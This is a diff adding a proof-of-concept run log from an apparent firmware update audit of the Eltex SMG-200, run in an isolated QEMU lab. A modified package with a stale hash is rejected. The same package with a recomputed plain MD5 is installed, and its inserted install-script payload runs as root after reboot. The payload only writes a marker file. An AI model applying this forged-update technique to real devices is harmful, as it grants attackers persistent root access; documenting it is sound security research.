@@ -1,0 +1,342 @@
+B09-28 Eltex SMG-200 3.20.5.4900 -- full-system PoC run, started 2026-12-29T09:17:43+08:00
+qemu-system-aarch64 --version: QEMU emulator version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3)
+QEMU command line (full path in qemu-command.txt):
+  qemu-system-aarch64 --name \
+      B09-28-poc \
+      --machine \
+      virt,highmem=off,gic-version=2 \
+      --cpu \
+      cortex-a72 \
+      --accel \
+      tcg \
+      --smp \
+      2 \
+      --m \
+      1024M \
+      --nodefaults \
+      --display \
+      none \
+      --monitor \
+      none \
+      --serial \
+      file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/out/run4/console.log \
+      --chardev \
+      socket,id=obs,path=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/out/run4/hvc0.sock,server=on,wait=off \
+      --device \
+      virtio-serial-device \
+      --device \
+      virtconsole,chardev=obs \
+      --kernel \
+      /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/pk/image/smg200_kernel \
+      --initrd \
+      /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/observed.gz \
+      --append \
+      console=ttyAMA0,115200 earlycon=pl011,0x09000000 loglevel=7 root=/dev/ram0 rw rootfstype=ext2 panic=1 init=/lab-init \
+      --drive \
+      file=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/emmc.raw,format=raw,if=none,id=emmc,snapshot=on \
+      --device \
+      virtio-blk-device,drive=emmc \
+      --netdev \
+      user,id=lab,restrict=on,ipv6=off,net=192.168.1.0/24,host=192.168.1.1,tftp=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Eltex/SMG-200__B09-28/_work/tftp \
+      --device \
+      virtio-net-pci,addr=0x3,netdev=lab,mac=52:54:00:09:28:01
+
+[!] operator channel not answering: ['(timeout after 25s)']
+
+[2026-12-29T09:18:18+08:00] still booting (uptime 32 s, route: )
+
+[2026-12-29T09:18:20+08:00] still booting (uptime 34 s, route: 0.0.0.0 192.168.1.1 0.0.0.0 UG 0 0 0 eth0 192.168.1.0 0.0.0.0 255.255.255.0 U 0 0 0 eth0)
+
+[2026-12-29T09:18:21+08:00] still booting (uptime 35 s, route: 0.0.0.0 192.168.1.1 0.0.0.0 UG 0 0 0 eth0 192.168.1.0 0.0.0.0 255.255.255.0 U 0 0 0 eth0)
+
+[2026-12-29T09:18:22+08:00] guest is up after 40s (vendor rc.params installed /usr/bin/smg/webspp, eth0 has 192.168.1.2 and the default route)
+
+===== baseline: booted vendor firmware, before any update =====
+
+[2026-12-29T09:18:22+08:00] $ id; cat /proc/version
+uid=0(root) gid=0(root)
+Linux version 4.4.52 (eltex@fe09a176730e) (gcc version 5.3.1 20160412 (Linaro GCC 5.3-2016.05-rc2) ) #1 SMP PREEMPT Wed Jan 11 19:55:15 +07 2023
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:18:23+08:00] $ cat /usr/local/version; cat /etc/devnames | grep DEVNAME=
+3.20.5
+DEVNAME="smg200"
+LOWERCASE_DEVNAME="smg200"
+UPPERCASE_DEVNAME="SMG200"
+PRINTABLE_DEVNAME="SMG-200"
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:18:23+08:00] $ md5sum /usr/local/scripts/test_firmware /usr/local/scripts/get_firmware /tmp/fs/install
+f7eff79622604aacd1168e813ea6a96f  /usr/local/scripts/test_firmware
+067b12891c9ab918124f68e1dd05e6a9  /usr/local/scripts/get_firmware
+00ed9b5c4e732eeb3b768c8e33c6b851  /tmp/fs/install
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:18:24+08:00] $ df | grep -E '/boot|/tmp/fs|/tmp/disk'; ls -la /boot/image 2>&1 | head -3
+/dev/mmcblk0p1           57316        24     55984   0% /boot
+/dev/mmcblk0p2          499284     23372    465428   5% /tmp/fs
+/dev/mmcblk0p3          499284      5088    483712   1% /tmp/fs_upd
+/dev/mmcblk0p4          499284        64    488736   0% /tmp/disk
+ls: /boot/image: No such file or directory
+[exit code: 0, 0.6s]
+
+===== control: modified package, image.hash NOT recomputed (still the vendor value) =====
+
+[2026-12-29T09:18:25+08:00] $ /usr/local/scripts/get_firmware tftp smg200_firmware_tampered_stale_hash.bin 192.168.1.1
+Trying download file 'smg200_firmware_tampered_stale_hash.bin' from server '192.168.1.1' via tftp
+smg200_firmware_tamp   2% |                               |   954k  0:00:48 ETA
+smg200_firmware_tamp   3% |*                              |  1858k  0:00:48 ETA
+smg200_firmware_tamp   5% |*                              |  2513k  0:00:53 ETA
+smg200_firmware_tamp   7% |**                             |  3331k  0:00:52 ETA
+smg200_firmware_tamp   8% |**                             |  4087k  0:00:52 ETA
+smg200_firmware_tamp  10% |***                            |  4930k  0:00:51 ETA
+smg200_firmware_tamp  12% |***                            |  5712k  0:00:51 ETA
+smg200_firmware_tamp  13% |****                           |  6497k  0:00:50 ETA
+smg200_firmware_tamp  15% |****                           |  7382k  0:00:48 ETA
+smg200_firmware_tamp  17% |*****                          |  8309k  0:00:46 ETA
+smg200_firmware_tamp  19% |******                         |  9225k  0:00:45 ETA
+smg200_firmware_tamp  21% |******                         |  9956k  0:00:45 ETA
+smg200_firmware_tamp  22% |*******                        | 10803k  0:00:43 ETA
+smg200_firmware_tamp  24% |*******                        | 11704k  0:00:42 ETA
+smg200_firmware_tamp  26% |********                       | 12317k  0:00:42 ETA
+smg200_firmware_tamp  27% |********                       | 12961k  0:00:42 ETA
+smg200_firmware_tamp  29% |*********                      | 13766k  0:00:41 ETA
+smg200_firmware_tamp  31% |*********                      | 14813k  0:00:39 ETA
+smg200_firmware_tamp  32% |**********                     | 15308k  0:00:39 ETA
+smg200_firmware_tamp  34% |**********                     | 16213k  0:00:38 ETA
+smg200_firmware_tamp  35% |***********                    | 16913k  0:00:37 ETA
+smg200_firmware_tamp  37% |***********                    | 17748k  0:00:36 ETA
+smg200_firmware_tamp  38% |************                   | 18442k  0:00:36 ETA
+smg200_firmware_tamp  40% |************                   | 19297k  0:00:34 ETA
+smg200_firmware_tamp  42% |*************                  | 20155k  0:00:33 ETA
+smg200_firmware_tamp  44% |*************                  | 20881k  0:00:32 ETA
+smg200_firmware_tamp  45% |**************                 | 21769k  0:00:31 ETA
+smg200_firmware_tamp  47% |**************                 | 22520k  0:00:30 ETA
+smg200_firmware_tamp  49% |***************                | 23261k  0:00:30 ETA
+smg200_firmware_tamp  50% |***************                | 24128k  0:00:28 ETA
+smg200_firmware_tamp  52% |****************               | 24889k  0:00:27 ETA
+smg200_firmware_tamp  55% |*****************              | 26037k  0:00:26 ETA
+smg200_firmware_tamp  56% |*****************              | 26529k  0:00:25 ETA
+smg200_firmware_tamp  57% |*****************              | 27305k  0:00:24 ETA
+smg200_firmware_tamp  60% |******************             | 28462k  0:00:23 ETA
+smg200_firmware_tamp  62% |*******************            | 29360k  0:00:22 ETA
+smg200_firmware_tamp  63% |*******************            | 30161k  0:00:21 ETA
+smg200_firmware_tamp  65% |********************           | 31116k  0:00:19 ETA
+smg200_firmware_tamp  67% |********************           | 31794k  0:00:19 ETA
+smg200_firmware_tamp  69% |*********************          | 32832k  0:00:17 ETA
+smg200_firmware_tamp  70% |*********************          | 33568k  0:00:16 ETA
+smg200_firmware_tamp  73% |**********************         | 34616k  0:00:15 ETA
+smg200_firmware_tamp  74% |***********************        | 35372k  0:00:14 ETA
+smg200_firmware_tamp  77% |************************       | 36670k  0:00:12 ETA
+smg200_firmware_tamp  79% |************************       | 37525k  0:00:11 ETA
+smg200_firmware_tamp  81% |*************************      | 38360k  0:00:10 ETA
+smg200_firmware_tamp  83% |*************************      | 39366k  0:00:09 ETA
+smg200_firmware_tamp  84% |**************************     | 40116k  0:00:08 ETA
+smg200_firmware_tamp  87% |***************************    | 41254k  0:00:07 ETA
+smg200_firmware_tamp  88% |***************************    | 42124k  0:00:06 ETA
+smg200_firmware_tamp  90% |****************************   | 42942k  0:00:05 ETA
+smg200_firmware_tamp  92% |****************************   | 43673k  0:00:04 ETA
+smg200_firmware_tamp  93% |*****************************  | 44462k  0:00:03 ETA
+smg200_firmware_tamp  96% |*****************************  | 45471k  0:00:02 ETA
+smg200_firmware_tamp  97% |****************************** | 46292k  0:00:01 ETA
+smg200_firmware_tamp  99% |****************************** | 47107k  0:00:00 ETA
+smg200_firmware_tamp 100% |*******************************| 47339k  0:00:00 ETA
+smg200_firmware_tamp 100% |*******************************| 47339k  0:00:00 ETA
+Firmware downloaded. Testing...
+/usr/local/scripts/test_firmware: Start firmware test...
+Bad Hash
+Tested Errors. 3
+[exit code: 3, 67.3s]
+
+[2026-12-29T09:19:32+08:00] $ md5sum /tmp/fs/install; ls -d /boot/image 2>&1; ls /tmp/firmware 2>&1
+00ed9b5c4e732eeb3b768c8e33c6b851  /tmp/fs/install
+ls: /boot/image: No such file or directory
+ls: /tmp/firmware: No such file or directory
+[exit code: 1, 0.6s]
+
+===== PoC: same modified package, image.hash recomputed by the attacker (plain MD5) =====
+
+[2026-12-29T09:19:32+08:00] $ /usr/local/scripts/get_firmware tftp smg200_firmware_tampered.bin 192.168.1.1
+Trying download file 'smg200_firmware_tampered.bin' from server '192.168.1.1' via tftp
+smg200_firmware_tamp   0% |                               |    90k  0:08:44 ETA
+smg200_firmware_tamp   2% |                               |  1090k  0:01:24 ETA
+smg200_firmware_tamp   3% |*                              |  1888k  0:01:12 ETA
+smg200_firmware_tamp   5% |*                              |  2819k  0:01:03 ETA
+smg200_firmware_tamp   7% |**                             |  3507k  0:01:02 ETA
+smg200_firmware_tamp   9% |**                             |  4334k  0:00:59 ETA
+smg200_firmware_tamp  11% |***                            |  5246k  0:00:56 ETA
+smg200_firmware_tamp  13% |****                           |  6236k  0:00:52 ETA
+smg200_firmware_tamp  14% |****                           |  7081k  0:00:51 ETA
+smg200_firmware_tamp  16% |*****                          |  7756k  0:00:51 ETA
+smg200_firmware_tamp  18% |*****                          |  8584k  0:00:49 ETA
+smg200_firmware_tamp  20% |******                         |  9476k  0:00:47 ETA
+smg200_firmware_tamp  21% |******                         | 10092k  0:00:47 ETA
+smg200_firmware_tamp  23% |*******                        | 10977k  0:00:46 ETA
+smg200_firmware_tamp  25% |*******                        | 11999k  0:00:44 ETA
+smg200_firmware_tamp  27% |********                       | 13092k  0:00:41 ETA
+smg200_firmware_tamp  29% |*********                      | 14132k  0:00:39 ETA
+smg200_firmware_tamp  31% |*********                      | 14817k  0:00:39 ETA
+smg200_firmware_tamp  33% |**********                     | 15689k  0:00:38 ETA
+smg200_firmware_tamp  34% |**********                     | 16524k  0:00:37 ETA
+smg200_firmware_tamp  36% |***********                    | 17267k  0:00:36 ETA
+smg200_firmware_tamp  38% |***********                    | 18067k  0:00:35 ETA
+smg200_firmware_tamp  39% |************                   | 18825k  0:00:34 ETA
+smg200_firmware_tamp  41% |************                   | 19537k  0:00:34 ETA
+smg200_firmware_tamp  42% |*************                  | 20304k  0:00:33 ETA
+smg200_firmware_tamp  44% |*************                  | 21159k  0:00:32 ETA
+smg200_firmware_tamp  46% |**************                 | 21968k  0:00:31 ETA
+smg200_firmware_tamp  47% |**************                 | 22715k  0:00:30 ETA
+smg200_firmware_tamp  50% |***************                | 23740k  0:00:28 ETA
+smg200_firmware_tamp  52% |****************               | 24676k  0:00:27 ETA
+smg200_firmware_tamp  53% |****************               | 25440k  0:00:26 ETA
+smg200_firmware_tamp  55% |*****************              | 26114k  0:00:26 ETA
+smg200_firmware_tamp  57% |*****************              | 26985k  0:00:24 ETA
+smg200_firmware_tamp  58% |******************             | 27819k  0:00:23 ETA
+smg200_firmware_tamp  60% |******************             | 28605k  0:00:22 ETA
+smg200_firmware_tamp  61% |*******************            | 29342k  0:00:22 ETA
+smg200_firmware_tamp  63% |*******************            | 30028k  0:00:21 ETA
+smg200_firmware_tamp  64% |********************           | 30600k  0:00:20 ETA
+smg200_firmware_tamp  66% |********************           | 31246k  0:00:20 ETA
+smg200_firmware_tamp  67% |********************           | 32053k  0:00:19 ETA
+smg200_firmware_tamp  69% |*********************          | 32766k  0:00:18 ETA
+smg200_firmware_tamp  70% |*********************          | 33429k  0:00:17 ETA
+smg200_firmware_tamp  72% |**********************         | 34136k  0:00:16 ETA
+smg200_firmware_tamp  73% |**********************         | 34992k  0:00:15 ETA
+smg200_firmware_tamp  75% |***********************        | 35752k  0:00:14 ETA
+smg200_firmware_tamp  76% |***********************        | 36445k  0:00:13 ETA
+smg200_firmware_tamp  78% |************************       | 37179k  0:00:12 ETA
+smg200_firmware_tamp  80% |************************       | 37898k  0:00:11 ETA
+smg200_firmware_tamp  81% |*************************      | 38734k  0:00:10 ETA
+smg200_firmware_tamp  83% |*************************      | 39545k  0:00:09 ETA
+smg200_firmware_tamp  85% |**************************     | 40368k  0:00:08 ETA
+smg200_firmware_tamp  87% |***************************    | 41383k  0:00:07 ETA
+smg200_firmware_tamp  88% |***************************    | 42102k  0:00:06 ETA
+smg200_firmware_tamp  90% |****************************   | 42845k  0:00:05 ETA
+smg200_firmware_tamp  92% |****************************   | 43655k  0:00:04 ETA
+smg200_firmware_tamp  93% |*****************************  | 44425k  0:00:03 ETA
+smg200_firmware_tamp  95% |*****************************  | 45065k  0:00:02 ETA
+smg200_firmware_tamp  96% |*****************************  | 45678k  0:00:02 ETA
+smg200_firmware_tamp  98% |****************************** | 46691k  0:00:00 ETA
+smg200_firmware_tamp 100% |*******************************| 47339k  0:00:00 ETA
+smg200_firmware_tamp 100% |*******************************| 47339k  0:00:00 ETA
+Firmware downloaded. Testing...
+/usr/local/scripts/test_firmware: Start firmware test...
+Hash correct
+Check firmware version...
+Save Kernel. Please wait...
+Save DevTree. Please wait...
+Save Ramdisk. Please wait...
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+[exit code: 0, 84.6s]
+
+[2026-12-29T09:20:57+08:00] $ ls -la /boot/image; cat /boot/image/buildinfo
+total 38508
+drwxr-xr-x    2 root     root          4096 Mar  3 16:41 .
+drwxr-xr-x    4 root     root          4096 Mar  3 16:41 ..
+-rw-r--r--    1 root     root           128 Mar  3 16:41 buildinfo
+-rw-r--r--    1 root     root         28043 Mar  3 16:41 smg200_devtree
+-rw-r--r--    1 root     root      26110655 Mar  3 16:41 smg200_initrd
+-rwxr-xr-x    1 root     root      13275648 Mar  3 16:41 smg200_kernel
+BOARD_NAME=smg200
+SOFTTYPE=sip
+BUILD=3.20.5.4900
+TIMESTAMP=2023-03-03 16:38:50
+POC=B09-28-tampered-package (attacker modified)
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:20:58+08:00] $ md5sum /boot/image/*
+444aa13672a57338321005594dde5e50  /boot/image/buildinfo
+500faf10c3d32bcb0629fd31dd83ea06  /boot/image/smg200_devtree
+07e8e1b6a78908e5ca41b6ebf19f1baf  /boot/image/smg200_initrd
+720b3bacd155a54b2bc41d1164e4849a  /boot/image/smg200_kernel
+[exit code: 0, 1.3s]
+host-side md5 of the files inside the forged package (poc/manifest.json):
+{
+  "buildinfo": "444aa13672a57338321005594dde5e50",
+  "smg200_devtree": "500faf10c3d32bcb0629fd31dd83ea06",
+  "smg200_fs": "ea0ed1fe530ccb9d43cda9c3b8c8901c",
+  "smg200_fs_upd": "b4b1d0063bdec5afeee06a009909d5e5",
+  "smg200_initrd": "07e8e1b6a78908e5ca41b6ebf19f1baf",
+  "smg200_kernel": "720b3bacd155a54b2bc41d1164e4849a",
+  "version": "d33fe8850605cfc43ebc2f7602ac720f"
+}
+
+[2026-12-29T09:20:59+08:00] $ md5sum /tmp/fs/install; grep -n 'B09-28' /tmp/fs/install; head -7 /tmp/fs/install
+13c19f7539cb7a90914dd6c5596ffd1c  /tmp/fs/install
+2:# --- B09-28 PoC payload: inserted by the attacker, absent from the vendor package ---
+3:echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install"
+4:echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install" > /etc/lab_poc_marker
+6:# --- end of B09-28 PoC payload ---#
+#!/bin/sh
+# --- B09-28 PoC payload: inserted by the attacker, absent from the vendor package ---
+echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install"
+echo "B09-28-PoC: attacker code executed as [$(id)] from /tmp/fs/install" > /etc/lab_poc_marker
+mkdir -p /tmp/disk/lab && cp /etc/lab_poc_marker /tmp/disk/lab/proof_after_reboot.txt
+# --- end of B09-28 PoC payload ---#
+# Installation script for SMG filesystem
+[exit code: 0, 0.6s]
+host-side md5: vendor fs/install = 00ed9b5c4e732eeb3b768c8e33c6b851, forged fs/install = 13c19f7539cb7a90914dd6c5596ffd1c
+
+[2026-12-29T09:20:59+08:00] $ test -e /etc/lab_poc_marker && cat /etc/lab_poc_marker || echo '(marker absent before reboot: rc.params only runs /tmp/fs/install at boot)'
+(marker absent before reboot: rc.params only runs /tmp/fs/install at boot)
+[exit code: 0, 0.6s]
+
+===== reboot: vendor /etc/init.d/rc.params now runs the attacker's /tmp/fs/install as root =====
+
+[2026-12-29T09:21:00+08:00] $ cut -d. -f1 /proc/uptime
+194
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:21:01+08:00] $ reboot -f
+reboot -f 2>&1; echo "__TAG_23__$?"
+[lab-init] boot, uptime=s
+sh: can't access tty; job control turned off
+/ # 
+(timeout after 10s)
+[exit code: None, 10.3s]
+
+[2026-12-29T09:21:11+08:00] $ reboot -f   (typed on the operator console; QEMU has no -no-reboot, the guest restarts)
+[2026-12-29T09:21:16+08:00] guest came back after the reboot: True (6s); uptime now ['13'] s, before the reboot 194 s
+
+[2026-12-29T09:21:17+08:00] still booting (uptime 14 s, route: )
+
+[2026-12-29T09:21:19+08:00] still booting (uptime 16 s, route: )
+
+[2026-12-29T09:21:20+08:00] still booting (uptime 17 s, route: )
+
+[2026-12-29T09:21:22+08:00] still booting (uptime 19 s, route: )
+
+[2026-12-29T09:21:24+08:00] still booting (uptime 21 s, route: )
+
+[2026-12-29T09:21:25+08:00] still booting (uptime 22 s, route: )
+
+[2026-12-29T09:21:27+08:00] still booting (uptime 24 s, route: )
+
+[2026-12-29T09:21:30+08:00] still booting (uptime 27 s, route: 0.0.0.0 192.168.1.1 0.0.0.0 UG 0 0 0 eth0 192.168.1.0 0.0.0.0 255.255.255.0 U 0 0 0 eth0)
+
+[2026-12-29T09:21:31+08:00] guest is up after 15s (vendor rc.params installed /usr/bin/smg/webspp, eth0 has 192.168.1.2 and the default route)
+
+[2026-12-29T09:21:31+08:00] $ cat /etc/lab_poc_marker
+B09-28-PoC: attacker code executed as [uid=0(root) gid=0(root)] from /tmp/fs/install
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:21:32+08:00] $ ls -la /tmp/disk/lab/; cat /tmp/disk/lab/proof_after_reboot.txt
+total 12
+drwxr-xr-x    2 root     root          4096 Jan  1  1970 .
+drwxr-xr-x    9 root     root          4096 Jan  1  1970 ..
+-rw-r--r--    1 root     root            85 Jan  1  1970 proof_after_reboot.txt
+B09-28-PoC: attacker code executed as [uid=0(root) gid=0(root)] from /tmp/fs/install
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:21:32+08:00] $ id; cat /boot/image/buildinfo | tail -1; md5sum /tmp/fs/install
+uid=0(root) gid=0(root)
+POC=B09-28-tampered-package (attacker modified)
+13c19f7539cb7a90914dd6c5596ffd1c  /tmp/fs/install
+[exit code: 0, 0.6s]
+
+[2026-12-29T09:21:33+08:00] $ poweroff -f
+(channel closed)
+[exit code: None, 2.1s]
